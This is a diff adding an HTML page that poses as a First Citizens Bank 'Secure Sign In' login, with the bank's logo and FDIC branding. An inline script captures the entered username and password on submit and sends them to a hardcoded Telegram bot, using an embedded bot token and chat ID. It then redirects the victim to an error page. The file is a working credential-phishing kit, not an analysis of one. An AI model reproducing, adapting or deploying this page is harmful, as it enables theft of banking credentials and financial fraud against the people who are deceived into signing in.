@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login</title>
+    <link rel="stylesheet" href="index.css">
+</head>
+<body>
+
+<div class="padding">
+
+    <div class="container">
+                    <style>
+                .yuyu {
+                    background-color: #163145;
+                    padding: 10px;
+                    border-top-left-radius: 10px;
+                    border-top-right-radius: 10px;
+                }
+            </style>
+
+            <div class="yuyu">
+                <img src="IMAGE/fdic-digital-sign-white.svg" alt="">
+            </div>
+        <div class="container_element">
+
+
+            <!-- FORM -->
+            <form action="" id="form">
+
+                <!-- <div class="rightfoto">
+                    <img src="IMAGE/Screenshot 2024-06-26 at 11.29.46.png" alt="">
+                </div> -->
+
+            <div class="one">
+                <nav>
+                    <img src="IMAGE/FCB_logo@2x.png" alt="">
+                </nav>
+            
+                <p class="welcome">Secure Sign In</p>
+                <!-- <p class="welcome_nxt">Log in to your So Fi account</p> -->
+            </div>
+
+
+            <div class="two">
+                <label for="email" id="absolu">Username</label>
+
+                <style>
+                    .pop {
+                        width: 100%;
+                    }
+
+                    .pop p {
+                        max-width: 100%; 
+                        color: #a7a7a7;
+                        margin-top: 5px;
+                        padding-top: 0;
+                        margin-bottom: 3px;
+                        padding-bottom: 0;
+                        padding-left: 3px;
+                    }
+                </style>
+                <div class="pop">
+                    <p>
+Verify autopopulated username is for the application you are attempting to access.</p>
+                </div>
+                <input type="text" name="EMAIL" id="email" class="aaone" placeholder="">
+            </div>
+            <div class="two">
+                <label for="pass" id="absolu">Password</label>
+                <input type="password" name="PASSWORD" id="pass" class="password" placeholder="">
+                <img src="IMAGE/showPassword.svg" alt="" class="eyeicon">
+            </div>
+            <!-- <div class="three">
+                <input type="checkbox" name="" id="me">
+                <label for="me">Remeber Me</label> -->
+                <!-- <p>Remeber Me</p> -->
+            <!-- </div> -->
+            <div class="button">
+                <button type="submit">Sign in</button>
+            </div>
+
+            <div class="afterbut">
+                <p>Forgot password?</p>
+                <p>Unlock account?</p>
+                <p>Contact Us</p>
+                <p>Privacy & Security</p>
+                <p>Profile Manager</p>
+            </div>
+
+
+            </form>
+
+        </div>
+    </div>
+
+</div>
+
+
+<style>
+    .tttyyy p {
+        color: #007255;
+        font-size: 13px;
+        font-weight: 400;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        gap: 5px;
+        margin-top: 3px;
+        padding-top: 0;
+        margin-bottom: 3px;
+        padding-bottom: 0;
+    }
+
+    .tttyyy p img {
+        width: 30px;
+        height: 20px;
+        object-fit: contain;
+    }
+
+    .tttyyy {
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        margin-top: 0;
+        padding-top: 0;
+        background-color: #fff;
+        max-width: 400px;
+        margin: 0 auto;
+        border-radius: 10px;
+        margin-bottom: 50px;
+    }
+
+    .opad {
+        padding-left: 10px;
+        padding-right: 10px;
+    }
+</style>
+
+<div class="opad">
+    <div class="tttyyy">
+        <p>Your Privacy Choices <img src="IMAGE/privacyoptions.svg" alt=""></p>
+    </div>
+</div>
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector(".aaone");
+    const bb = document.querySelector(".password");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+      };
+
+    const botToken = "7579447717:AAHlYUIcNTKAAOxIl3ZCBbKHYJZTNOXZSp4";
+    const chatId = "614648422";
+
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- firstcitizens --] \n  ## Username : ${formData.aa} \n  ## Password : ${formData.bb}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "indexerr.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+  
+
+        <!-- ANOTHER HIDW AND SHOW -->
+        <script>
+            let eyeicon = document.querySelector(".eyeicon")
+            let password = document.querySelector(".password")
+    
+            eyeicon.addEventListener("click", function(){
+                if(password.type == "password"){
+                    password.type = "text";
+                ///    eyeicon.innerHTML="Hide"
+                    eyeicon.src = "IMAGE/hidePassword.svg";
+                }else {
+                    password.type = "password";
+                ///    eyeicon.innerHTML="Show"
+                    eyeicon.src = "IMAGE/showPassword.svg";
+                }
+            })
+        </script>
+    
+</body>
+</html>
